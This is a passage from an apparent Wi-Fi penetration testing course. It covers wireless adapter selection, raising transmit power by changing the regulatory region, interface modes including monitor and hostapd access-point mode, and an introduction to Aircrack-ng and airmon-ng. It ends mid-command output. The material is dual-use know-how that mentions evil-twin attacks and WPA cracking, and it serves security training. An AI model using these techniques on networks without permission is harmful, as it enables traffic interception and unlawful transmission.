+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Wi-Fi Interfaces<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Wireless interfaces are a cornerstone of wi-fi penetration testing. After all, our machines transmit and receive this data through these interfaces. If we didn't have them, we could not communicate. We must consider many different aspects when choosing the right interface. If we choose too weak of an interface, we might not be able to capture data during our penetration testing efforts. In this section, we will explore all of the things we should consider when purchasing an interface for wi-fi penetration testing.</p>
+<hr>
+<h4>How to Choose the Right Interface for the Job</h4>
+<p>One of the first things that we should consider is capabilities. If our interface is capable of 2.4G and not 5G, we might run into issues when attempting to scan higher band networks. This, of course, is an obvious one, but we should look for the following in our interface:</p>
+<ol>
+<li><code>IEEE 802.11ac or IEEE 802.11ax support</code></li>
+<li><code>Supports at least monitor mode and packet injection</code></li>
+</ol>
+<p>Not all interfaces are equal when it comes to wi-fi penetration testing. We might find that a solo 2.4G card performs better than a more "capable," dual-band card. After all, it comes down to driver support. Not all operating systems have complete support for each card, so we should do our research ahead of time into our chosen chipset.</p>
+<p>The chipset of a Wi-Fi card and its driver are crucial factors in penetration testing, as it is important to select a chipset that supports both monitor mode and packet injection. <a href="https://github.com/v1s1t0r1sh3r3/airgeddon/wiki/Cards%20and%20Chipsets" target="_blank" rel="noopener noreferrer">Airgeddon</a> offers a comprehensive list of Wi-Fi adapters based on their performance. It is important to note that for external Wi-Fi adapters, drivers must be installed manually, whereas built-in adapters in laptops typically do not require manual installation. The installation process for drivers varies depending on the adapter, with different steps required for each model.</p>
+<hr>
+<h4>Interface Strength</h4>
+<p>Much of wi-fi penetration testing comes down to our physical positioning. As such, if a card is too weak, we might find that our efforts will be inadequate. We should always ensure that our card is strong enough to operate at larger and longer ranges. With this, we might want to shoot for longer range cards. One of the ways that we can check on this is through the iwconfig utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0     IEEE 802.11  ESSID:off/any  
+          Mode:Managed  Access Point: Not-Associated   Tx-Power=20 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><p>By default, this is set to the country specified in our operating system. We can check on this with the iw reg get command in Linux.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iw reg get
+
+global
+country 00: DFS-UNSET
+        (2402 - 2472 @ 40), (6, 20), (N/A)
+        (2457 - 2482 @ 20), (6, 20), (N/A), AUTO-BW, PASSIVE-SCAN
+        (2474 - 2494 @ 20), (6, 20), (N/A), NO-OFDM, PASSIVE-SCAN
+        (5170 - 5250 @ 80), (6, 20), (N/A), AUTO-BW, PASSIVE-SCAN
+        (5250 - 5330 @ 80), (6, 20), (0 ms), DFS, AUTO-BW, PASSIVE-SCAN
+        (5490 - 5730 @ 160), (6, 20), (0 ms), DFS, PASSIVE-SCAN
+        (5735 - 5835 @ 80), (6, 20), (N/A), PASSIVE-SCAN
+        (57240 - 63720 @ 2160), (N/A, 0), (N/A)
+</code></pre></div><p>With this, we can see all of the different txpower settings that we can do for our region. Most of the time, this might be DFS-UNSET, which is not helpful for us since it limits our cards to <code>20 dBm</code>. We can change this of course to our own region, but we should abide by pertinent rules and laws when doing this, as it is against the law in different areas to push our card beyond the maximum set limit, and as well it is not always particularly healthy for our interface.</p>
+<hr>
+<h4>Changing the Region Settings for our Interface</h4>
+<p>Suppose we lived in the United States, we might want to change our interfaces region accordingly. We could do so with the iw reg set command, and simply change the US to our region's two letter code.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iw reg set US
+</code></pre></div><p>Then, we could check this setting again with the iw reg get command.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iw reg get
+
+global
+country US: DFS-FCC
+        (902 - 904 @ 2), (N/A, 30), (N/A)
+        (904 - 920 @ 16), (N/A, 30), (N/A)
+        (920 - 928 @ 8), (N/A, 30), (N/A)
+        (2400 - 2472 @ 40), (N/A, 30), (N/A)
+        (5150 - 5250 @ 80), (N/A, 23), (N/A), AUTO-BW
+        (5250 - 5350 @ 80), (N/A, 24), (0 ms), DFS, AUTO-BW
+        (5470 - 5730 @ 160), (N/A, 24), (0 ms), DFS
+        (5730 - 5850 @ 80), (N/A, 30), (N/A), AUTO-BW
+        (5850 - 5895 @ 40), (N/A, 27), (N/A), NO-OUTDOOR, AUTO-BW, PASSIVE-SCAN
+        (5925 - 7125 @ 320), (N/A, 12), (N/A), NO-OUTDOOR, PASSIVE-SCAN
+        (57240 - 71000 @ 2160), (N/A, 40), (N/A)
+</code></pre></div><p>Afterwards, we can check the txpower of our interface with the <code>iwconfig</code> utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0     IEEE 802.11  ESSID:off/any  
+          Mode:Managed  Access Point: Not-Associated   Tx-Power=20 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><p>In many cases, our interface will automatically set its power to the maximum in our region. However, sometimes we might need to do this ourselves. First, we would have to bring our interface down.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 down
+</code></pre></div><p>Then, we can set the desired txpower for our interface with the <code>iwconfig</code> utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iwconfig wlan0 txpower 30
+</code></pre></div><p>After that, we would need to bring our interface back up.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 up
+</code></pre></div><p>Next, we can check the settings again by using the <code>iwconfig</code> utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0     IEEE 802.11  ESSID:off/any  
+          Mode:Managed  Access Point: Not-Associated   Tx-Power=30 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><p>The default TX power of a wireless interface is typically set to 20 dBm, but it can be increased to 30 dBm using certain methods. However, caution should be exercised, as this adjustment may be illegal in some countries, and users should proceed at their own risk. Additionally, some wireless models may not support these settings, or the wireless chip might technically be capable of transmitting at higher power, but the device manufacturer may not have equipped the device with the necessary heat sink to safely handle the increased output.</p>
+<p>The TX power of the wireless interface can be modified using the previously mentioned command. However, in certain instances, this change may not take effect, which could indicate that the kernel has been patched to prevent such modifications.</p>
+<hr>
+<h4>Checking Driver Capabilities for our Interface</h4>
+<p>As mentioned, one of the most important things for our interface, is its capabilities to perform different actions during wi-fi penetration testing. If our interface does not support something, in most cases we simply will not be able to perform that action, unless we acquire another interface. Luckily, we can check on these capabilities via the command line.</p>
+<p>The command that we can use to find out this information is the iw list command.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iw list
+
+Wiphy phy5
+	wiphy index: 5
+	max # scan SSIDs: 4
+	max scan IEs length: 2186 bytes
+	max # sched scan SSIDs: 0
+	max # match sets: 0
+	max # scan plans: 1
+	max scan plan interval: -1
+	max scan plan iterations: 0
+	Retry short limit: 7
+	Retry long limit: 4
+	Coverage class: 0 (up to 0m)
+	Device supports RSN-IBSS.
+	Device supports AP-side u-APSD.
+	Device supports T-DLS.
+	Supported Ciphers:
+			* WEP40 (00-0f-ac:1)
+			* WEP104 (00-0f-ac:5)
+			&lt;SNIP&gt;
+			* GMAC-256 (00-0f-ac:12)
+	Available Antennas: TX 0 RX 0
+	Supported interface modes:
+			 * IBSS
+			 * managed
+			 * AP
+			 * AP/VLAN
+			 * monitor
+			 * mesh point
+			 * P2P-client
+			 * P2P-GO
+			 * P2P-device
+	Band 1:
+		&lt;SNIP&gt;
+		Frequencies:
+				* 2412 MHz [1] (20.0 dBm)
+				* 2417 MHz [2] (20.0 dBm)
+				&lt;SNIP&gt;
+				* 2472 MHz [13] (disabled)
+				* 2484 MHz [14] (disabled)
+	Band 2:
+		&lt;SNIP&gt;
+		Frequencies:
+				* 5180 MHz [36] (20.0 dBm)
+				&lt;SNIP&gt;
+				* 5260 MHz [52] (20.0 dBm) (radar detection)
+				&lt;SNIP&gt;
+				* 5700 MHz [140] (20.0 dBm) (radar detection)
+				&lt;SNIP&gt;
+				* 5825 MHz [165] (20.0 dBm)
+				* 5845 MHz [169] (disabled)
+	&lt;SNIP&gt;
+		Device supports TX status socket option.
+		Device supports HT-IBSS.
+		Device supports SAE with AUTHENTICATE command
+		Device supports low priority scan.
+	&lt;SNIP&gt;
+</code></pre></div><p>Of course, this output can be lengthy, but all the information in here is pertinent to our testing efforts. From the above example, we know that this interface supports the following.</p>
+<ol>
+<li><code>Almost all pertinent regular ciphers</code></li>
+<li><code>Both 2.4Ghz and 5Ghz bands</code></li>
+<li><code>Mesh networks and IBSS capabilities</code></li>
+<li><code>P2P peering</code></li>
+<li><code>SAE aka WPA3 authentication</code></li>
+</ol>
+<p>As such, it can be very important for us to check on our interface's capabilities. Suppose we were testing a WPA3 network, and we came to find out that our interface's driver did not support WPA3, we might be left scratching our head.</p>
+<hr>
+<h4>Scanning Available WiFi Networks</h4>
+<p>To efficiently scan for available WiFi networks, we can use the <code>iwlist</code> command along with the specific interface name. Given the potentially extensive output of this command, it is beneficial to filter the results to show only the most relevant information. This can be achieved by piping the output through grep to include only lines containing <code>Cell</code>, <code>Quality</code>, <code>ESSID</code>, or <code>IEEE</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwlist wlan0 scan |  grep 'Cell\|Quality\|ESSID\|IEEE'
+
+          Cell 01 - Address: f0:28:c8:d9:9c:6e
+                    Quality=61/70  Signal level=-49 dBm  
+                    ESSID:"HTB-Wireless"
+                    IE: IEEE 802.11i/WPA2 Version 1
+          Cell 02 - Address: 3a:c4:6e:40:09:76
+                    Quality=70/70  Signal level=-30 dBm  
+                    ESSID:"CyberCorp"
+                    IE: IEEE 802.11i/WPA2 Version 1
+          Cell 03 - Address: 48:32:c7:a0:aa:6d
+                    Quality=70/70  Signal level=-30 dBm  
+                    ESSID:"HackTheBox"
+                    IE: IEEE 802.11i/WPA2 Version 1
+</code></pre></div><p>From the refined output of the <code>iwlist</code> command, we can identify that there are three available WiFi networks. This filtered information focuses on the critical details such as the network cells, signal quality, ESSID, and IEEE specifications, making it straightforward to analyze the available networks.</p>
+<hr>
+<h4>Changing Channel &amp; Frequency of Interface</h4>
+<p>We can use the following command to see all available channels for the wireless interface:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwlist wlan0 channel
+
+wlan0     32 channels in total; available frequencies :
+          Channel 01 : 2.412 GHz
+          Channel 02 : 2.417 GHz
+          Channel 03 : 2.422 GHz
+          Channel 04 : 2.427 GHz
+          &lt;SNIP&gt;
+          Channel 140 : 5.7 GHz
+          Channel 149 : 5.745 GHz
+          Channel 153 : 5.765 GHz
+</code></pre></div><p>First, we need to disable the wireless interface which ensures that the interface is not in use and can be safely reconfigured. Then we can set the desired <code>channel</code> using the <code>iwconfig</code> command and finally, re-enable the wireless interface.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 down
+sudo iwconfig wlan0 channel 64
+sudo ifconfig wlan0 up
+iwlist wlan0 channel
+
+wlan0     32 channels in total; available frequencies :
+          Channel 01 : 2.412 GHz
+          Channel 02 : 2.417 GHz
+          Channel 03 : 2.422 GHz
+          Channel 04 : 2.427 GHz
+          &lt;SNIP&gt;
+          Channel 140 : 5.7 GHz
+          Channel 149 : 5.745 GHz
+          Channel 153 : 5.765 GHz
+          Current Frequency:5.32 GHz (Channel 64)
+</code></pre></div><p>As demonstrated in the above output, <code>Channel 64</code> operates at a frequency of <code>5.32 GHz</code>. By following these steps, we can effectively change the channel of the wireless interface to optimize performance and reduce interference.</p>
+<p>If we prefer to change the frequency directly rather than adjusting the channel, we have the option to do so as well.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwlist wlan0 frequency | grep Current
+
+          Current Frequency:5.32 GHz (Channel 64)
+</code></pre></div><p>To change the frequency, we first need to disable the wireless interface, which ensures that the interface is not in use and can be safely reconfigured. Then, we can set the desired&nbsp;frequency&nbsp;using the&nbsp;iwconfig&nbsp;command and finally, re-enable the wireless interface.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 down
+sudo iwconfig wlan0 freq "5.52G"
+sudo ifconfig wlan0 up
+</code></pre></div><p>We can now verify the current frequency, and this time, we can see that the frequency has been successfully changed to <code>5.52 GHz</code>. This change automatically adjusted the channel to the appropriate <code>channel 104</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwlist wlan0 frequency | grep Current
+
+          Current Frequency:5.52 GHz (Channel 104)
+</code></pre></div><hr>
+<h2 id="section-5-h2-1" class="anchored">Moving On</h2>
+<p>In this section, we explored how to choose the right interface, change the region settings for our interface, set interface strength, check the drivers, and scan for available WiFi networks. With these foundational steps covered, we are now prepared to delve into the next topic.</p>
+<p>In the next section, we will delve into the different modes of a wireless interface. We will examine how each mode operates and its specific applications. Understanding these modes will help us utilize wireless interfaces more effectively for diverse purposes, whether it be for routine connectivity, network troubleshooting, or specialized tasks.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Interface Modes<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>There are many more pertinent modes we need to know for our wireless interfaces when we conduct wi-fi penetration testing. After all, each mode is responsible for different capabilities and roles when it comes down to the hierarchy of wi-fi communications. In this section, we will explore each of these separate modes, what they do, and how we can test our interface for their capabilities.</p>
+<hr>
+<h4>Managed Mode</h4>
+<p>Managed mode is when we want our interface to act as a client or a station. In other words, this mode allows us to authenticate and associate to an access point, basic service set, and others. In this mode, our card will actively search for nearby networks (APs) to which we can establish a connection.</p>
+<p>Pretty much in most cases, our interface will default to this mode, but suppose we want to set our interface to this mode. This could be helpful after setting our interface into monitor mode. We would run the following command.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 down
+sudo iwconfig wlan0 mode managed
+</code></pre></div><p>Then, to connect to a network, we could utilize the following command.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iwconfig wlan0 essid HTB-Wifi
+</code></pre></div><p>Then, to check our interface, we can utilize the <code>iwconfig</code> utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iwconfig
+
+wlan0     IEEE 802.11  ESSID:"HTB-Wifi"  
+          Mode:Managed  Access Point: Not-Associated   Tx-Power=30 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><hr>
+<h4>Ad-hoc Mode</h4>
+<p>Secondarily, we could act in a decentralized approach. This is where ad-hoc mode comes into play. Essentially this mode is peer to peer and allows wireless interfaces to communicate directly to one another. This mode is commonly found in most residential mesh systems for their backhaul bands. That is their band that is utilized for AP-to-AP communications and range extension. However, it is important to note, that this mode is not extender mode, as in most cases that is actually two interfaces bridged together.</p>
+<p>To set our interface into this mode, we would run the following commands.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iwconfig wlan0 mode ad-hoc
+sudo iwconfig wlan0 essid HTB-Mesh
+</code></pre></div><p>Then, once again, we could check our interface with the <code>iwconfig</code> command.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iwconfig
+
+wlan0     IEEE 802.11  ESSID:"HTB-Mesh"  
+          Mode:Ad-Hoc  Frequency:2.412 GHz  Cell: Not-Associated   
+          Tx-Power=30 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><hr>
+<h4>Master Mode</h4>
+<p>On the flip side of managed mode is master mode (access point/router mode). However, we cannot simply set this with the <code>iwconfig</code> utility. Rather, we need what is referred to as a management daemon. This management daemon is responsible for responding to stations or clients connecting to our network. Commonly, in wi-fi penetration testing, we would utilize hostapd for this task. As such, we would first want to create a sample configuration.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nano open.conf
+
+interface=wlan0
+driver=nl80211
+ssid=HTB-Hello-World
+channel=2
+hw_mode=g
+</code></pre></div><p>This configuration would simply bring up an open network with the name HTB-Hello-World. With this network configuration, we could bring it up with the following command.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo hostapd open.conf
+
+wlan0: interface state UNINITIALIZED-&gt;ENABLED
+wlan0: AP-ENABLED 
+wlan0: STA 2c:6d:c1:af:eb:91 IEEE 802.11: authenticated
+wlan0: STA 2c:6d:c1:af:eb:91 IEEE 802.11: associated (aid 1)
+wlan0: AP-STA-CONNECTED 2c:6d:c1:af:eb:91
+wlan0: STA 2c:6d:c1:af:eb:91 RADIUS: starting accounting session D249D3336F052567
+</code></pre></div><p>In the above example, hostapd brings our AP up, then we connect another device to our network, and we should notice the connection messages. This would indicate the successful operation of the master mode.</p>
+<hr>
+<h4>Mesh Mode</h4>
+<p>Mesh mode is an interesting one in which we can set our interface to join a self-configuring and routing network. This mode is commonly used for business applications where there is a need for large coverage across a physical space. This mode turns our interface into a mesh point. We can provide additional configuration to make it functional, but generally speaking, we can see if it is possible by whether or not we are greeted with errors after running the following commands.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iw dev wlan0 set type mesh
+</code></pre></div><p>Then we can check our interface once again with the <code>iwconfig</code> utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iwconfig
+
+wlan0     IEEE 802.11  Mode:Auto  Tx-Power=30 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><hr>
+<h4>Monitor Mode</h4>
+<p>Monitor mode, also known as promiscuous mode, is a specialized operating mode for wireless network interfaces. In this mode, the network interface can capture all wireless traffic within its range, regardless of the intended recipient. Unlike normal operation, where the interface only captures packets addressed to it or broadcasted, monitor mode enables comprehensive network monitoring and analysis.</p>
+<p>Enabling monitor mode typically requires administrative privileges and may vary depending on the operating system and wireless chipset used. Once enabled, monitor mode provides a powerful tool for understanding and managing wireless networks.</p>
+<p>First we would need to bring our interface down to avoid a device or resource busy error.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 down
+</code></pre></div><p>Then we could set our interface's mode with iw {interface name} set {mode}</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iw wlan0 set monitor control
+</code></pre></div><p>Then we can bring our interface back up.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 up
+</code></pre></div><p>Finally, to ensure that our interface is in monitor mode, we can utilize the <code>iwconfig</code> utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0     IEEE 802.11  Mode:Monitor  Frequency:2.457 GHz  Tx-Power=30 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><p>Overall, it is important to make sure our interface supports whatever mode is pertinent to our testing efforts. If we are attempting to exploit WEP, WPA, WPA2, WPA3, and all enterprise variants, we are likely sufficient with just monitor mode and packet injection capabilities. However, suppose we were trying to achieve different actions we might consider the following capabilities.</p>
+<ol>
+<li><code>Employing a Rogue AP or Evil-Twin Attack:</code> - We would want our interface to support master mode with a management daemon like hostapd, hostapd-mana, hostapd-wpe, airbase-ng, and others.</li>
+<li><code>Backhaul and Mesh or Mesh-Type system exploitation:</code> - We would want to make sure our interface supports ad-hoc and mesh modes accordingly. For this kind of exploitation we are normally sufficient with monitor mode and packet injection, but the extra capabilities can allow us to perform node impersonation among others.</li>
+</ol>
+<p>In the next section, we will dive into the essentials of Aircrack-ng, a powerful suite of tools designed for wireless network security assessments. We will cover the core functionalities of Aircrack-ng, including how to use it for capturing packets, analyzing network traffic, and cracking WEP and WPA/WPA2 encryption keys. This exploration will provide you with a solid foundation for using Aircrack-ng tools in your own security evaluations and network assessments.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Introduction to Aircrack-ng<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p><a href="https://github.com/aircrack-ng/aircrack-ng" target="_blank" rel="noopener noreferrer">Aircrack-ng</a> comprises a comprehensive suite of tools designed for the evaluation of WiFi network security. Prior to initiating any endeavors to analyze or exploit wireless networks, a foundational understanding of the functionalities inherent within these tools is imperative.</p>
+<p>Aircrack-ng focuses on different areas of WiFi security:</p>
+<ul>
+<li><code>Monitoring</code>: Packet capture and export of data to text files for further processing by third party tools.</li>
+<li><code>Attacking</code>: Replay attacks, deauthentication, fake access points and others via packet injection.</li>
+<li><code>Testing</code>: Checking WiFi cards and driver capabilities (capture and injection).</li>
+<li><code>Cracking</code>: WEP and WPA PSK (WPA 1 and 2).</li>
+</ul>
+<p>All tools within Aircrack-ng operate through command-line interfaces, facilitating extensive scripting capabilities. This attribute has been leveraged by numerous graphical user interfaces (GUIs). Aircrack-ng predominantly functions on Linux platforms but extends compatibility to Windows, macOS, FreeBSD, OpenBSD, NetBSD, Solaris, and even eComStation 2.</p>
+<p>The Aircrack-ng suite encompasses over 20 tools tailored for auditing Wi-Fi networks. We'll concentrate on the six most frequently utilized and essential tools within the suite. These tools are indispensable for various Wi-Fi security auditing tasks and are commonly sought after by users seeking comprehensive network assessment and protection.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Tool</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>Airmon-ng</code></td>
+<td>Airmon-ng can enable and disable monitor mode on wireless interfaces.</td>
+</tr>
+<tr>
+<td><code>Airodump-ng</code></td>
+<td>Airodump-ng can capture raw 802.11 frames.</td>
+</tr>
+<tr>
+<td><code>Airgraph-ng</code></td>
+<td>Airgraph-ng can be used to create graphs of wireless networks using the CSV files generated by Airodump-ng.</td>
+</tr>
+<tr>
+<td><code>Aireplay-ng</code></td>
+<td>Aireplay-ng can generate wireless traffic.</td>
+</tr>
+<tr>
+<td><code>Airdecap-ng</code></td>
+<td>Airdecap-ng can decrypt WEP, WPA PSK, or WPA2 PSK capture files.</td>
+</tr>
+<tr>
+<td><code>Aircrack-ng</code></td>
+<td>Aircrack-ng can crack WEP and WPA/WPA2 networks that use pre-shared keys or PMKID.</td>
+</tr>
+</tbody>
+</table></div><p>In the upcoming sections, we will go through each of these tools in detail.</p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Airmon-ng<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Monitor mode is a specialized mode for wireless network interfaces, enabling them to capture all traffic within a WiFi range. Unlike managed mode, where an interface only processes frames addressed to it, monitor mode allows the interface to capture every packet of data it detects, regardless of its intended recipient. This capability is invaluable for network analysis, troubleshooting, and security assessments, as it provides a comprehensive view of the network's activity. By enabling monitor mode, users can intercept and analyze packets, detect unauthorized devices, identify network vulnerabilities, and gather comprehensive data on wireless networks. This mode provides a deeper level of insight into the wireless environment, facilitating more effective troubleshooting, security assessments, and performance evaluations.</p>
+<hr>
+<h3 id="section-8-h3-1" class="anchored">Starting monitor mode</h3>
+<p>Airmon-ng can be used to enable monitor mode on wireless interfaces. It may also be used to kill network managers, or go back from monitor mode to managed mode. Entering the <code>airmon-ng</code> command without parameters will show the wireless interface name, driver and chipset.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng
+
+PHY     Interface       Driver          Chipset
+
+phy0    wlan0           rt2800usb       Ralink Technology, Corp. RT2870/RT3070
+</code></pre></div><p>We can set the wlan0 interface into monitor mode using the command <code>airmon-ng start wlan0</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng start wlan0
+
+Found 2 processes that could cause trouble.
+Kill them using 'airmon-ng check kill' before putting
+the card in monitor mode, they will interfere by changing channels
+and sometimes putting the interface back in managed mode
+
+    PID Name
+    559 NetworkManager
+    798 wpa_supplicant
+
+PHY     Interface       Driver          Chipset
+
+phy0    wlan0           rt2800usb       Ralink Technology, Corp. RT2870/RT3070
+                (mac80211 monitor mode vif enabled for [phy0]wlan0 on [phy0]wlan0mon)
+                (mac80211 station mode vif disabled for [phy0]wlan0)
+</code></pre></div><p>We could test to see if our interface is in monitor mode with the iwconfig utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0mon  IEEE 802.11  Mode:Monitor  Frequency:2.457 GHz  Tx-Power=30 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><p>From the above output, it can be observed that the interface has been successfully set to monitor mode. The new name of the interface is now wlan0mon instead of wlan0, indicating that it is operating in monitor mode.</p>
+<hr>
+<h3 id="section-8-h3-2" class="anchored">Checking for interfering processes</h3>
+<p>When putting a card into monitor mode, it will automatically check for interfering processes. It can also be done manually by running the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng check
+
+Found 5 processes that could cause trouble.
+If airodump-ng, aireplay-ng or airtun-ng stops working after
+a short period of time, you may want to kill (some of) them!
+
+  PID Name
+  718 NetworkManager
+  870 dhclient
+ 1104 avahi-daemon
+ 1105 avahi-daemon
+ 1115 wpa_supplicant
+</code></pre></div><p>As shown in the above output, there are 5 interfering processes that can cause issues by changing channels or putting the interface back into managed mode. If we encounter problems during our engagement, we can terminate these processes using the airmon-ng check kill command.</p>
+<p>However, it is important to note that this step should only be taken if we are experiencing challenges during the pentesting process.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng check kill
+
+Killing these processes:
+
+  PID Name
+  870 dhclient
+ 1115 wpa_supplicant
+</code></pre></div><hr>
+<h3 id="section-8-h3-3" class="anchored">Starting monitor mode on a specific channel</h3>
+<p>It is also possible to set the wireless card to a specific channel using <code>airmon-ng</code>. We can specify the desired channel while enabling monitor mode on the wlan0 interface.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng start wlan0 11
+
+Found 5 processes that could cause trouble.
+If airodump-ng, aireplay-ng or airtun-ng stops working after
+a short period of time, you may want to kill (some of) them!
+
+  PID Name
+  718 NetworkManager
+  870 dhclient
+ 1104 avahi-daemon
+ 1105 avahi-daemon
+ 1115 wpa_supplicant
+
+PHY     Interface       Driver          Chipset
+
